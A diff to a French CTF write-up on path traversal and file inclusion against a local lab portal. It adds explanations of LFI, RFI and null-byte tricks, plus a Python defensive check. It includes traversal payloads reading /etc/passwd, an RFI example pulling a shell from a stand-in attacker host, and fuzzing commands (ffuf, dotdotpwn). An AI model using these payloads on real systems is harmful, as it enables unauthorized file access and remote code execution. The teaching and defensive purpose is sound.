@@ -2,6 +2,24 @@
 
 Challenge cible : **http://localhost:5004/** (portail doc). Paramètre `?page=` lu directement sur le disque, sans validation.
 
+## Résumé
+
+Quand une application lit un fichier dont le nom ou le chemin vient de l'utilisateur, sans le valider, la séquence `../` ("dossier parent") lui permet de sortir du dossier prévu et de remonter n'importe où dans le système de fichiers — jusqu'à lire des fichiers de configuration, du code source, ou des secrets qui n'ont jamais été conçus pour être servis au public.
+
+## Sous-types
+
+### Path Traversal simple
+On remonte l'arborescence avec `../` pour lire un fichier arbitraire en LECTURE seule, sur le système de la cible — exactement le cas de ce challenge.
+
+### Local File Inclusion (LFI) proprement dit
+Dans des langages comme PHP, le fichier n'est pas seulement lu mais **exécuté** (`include()`, `require()`). Si on arrive à faire écrire du code (ex: dans un log, un fichier de session) puis à l'inclure, la lecture de fichier devient exécution de code (RCE) — voir "log poisoning" ci-dessous.
+
+### Remote File Inclusion (RFI)
+Variante où la fonction d'inclusion accepte une URL distante (`?page=http://attaquant/shell.php`) plutôt qu'un chemin local : le serveur télécharge et exécute du code hébergé par l'attaquant. Nécessite une configuration permissive (`allow_url_include=On` en PHP), de plus en plus rare.
+
+### Null byte injection (historique)
+Sur de vieux systèmes (PHP < 5.3.4), ajouter `%00` après le nom de fichier tronquait la chaîne côté C sous-jacent, permettant de contourner un suffixe imposé (ex: `.php` forcé) : `page=../../etc/passwd%00`. Obsolète sur les runtimes modernes, mais bon réflexe à connaître si tu croises un vieux système.
+
 ## Comment ça marche
 
 Le serveur fait l'équivalent de :
@@ -82,8 +100,18 @@ ffuf -u "http://localhost:5004/?page=FUZZ" -w /usr/share/wordlists/traversal.txt
 dotdotpwn -m http -h localhost -p 5004 -k "root:"
 ```
 
-## À retenir pour se défendre
+## Défense
 
 - Ne jamais construire un chemin fichier à partir d'une entrée utilisateur brute.
-- Normaliser (`os.path.realpath`) puis vérifier que le résultat reste **sous** le dossier autorisé.
-- Préférer une liste blanche de noms de fichiers autorisés plutôt qu'un filtrage de `../`.
+- Normaliser puis vérifier que le résultat reste **sous** le dossier autorisé — la correction du challenge serait :
+
+```python
+import os
+base = os.path.realpath("/app/pages")
+target = os.path.realpath(os.path.join(base, page))
+if not target.startswith(base + os.sep):
+    abort(400)  # tentative de sortie du dossier autorisé
+```
+
+- Préférer une liste blanche de noms de fichiers autorisés (un `dict` id → chemin fixe) plutôt qu'un filtrage de `../`, toujours contournable par un encodage oublié.
+- Ne jamais faire confiance à une extension de fichier ou un filtrage de chaîne seul (`%00`, double encodage, etc. le prouvent).
